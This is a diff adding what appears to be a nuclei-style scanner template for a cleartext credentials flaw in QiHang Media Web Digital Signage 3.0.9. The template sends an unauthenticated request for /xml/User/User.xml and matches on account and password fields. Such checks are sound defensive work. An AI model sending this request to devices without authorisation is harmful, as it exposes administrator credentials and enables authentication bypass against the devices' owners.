@@ -1,0 +1,31 @@
+id: qihang-media-disclosure
+name: QiHang Media Web Digital Signage 3.0.9 - Cleartext Credentials Disclosure
+author: gy741
+severity: high
+description: QiHang Media Web Digital Signage 3.0.9 suffers from a clear-text credentials disclosure vulnerability that allows an unauthenticated attacker to issue a request to an unprotected directory that hosts an XML file /xml/User/User.xml and obtain administrative login information that allows for a successful authentication bypass attack.
+tags:
+- qihang
+- exposure
+- vuln
+- nuclei
+references:
+- https://www.zeroscience.mk/en/vulnerabilities/ZSL-2020-5579.php
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /xml/User/User.xml
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <?xml version
+    - <Users>
+    - account=
+    - password=
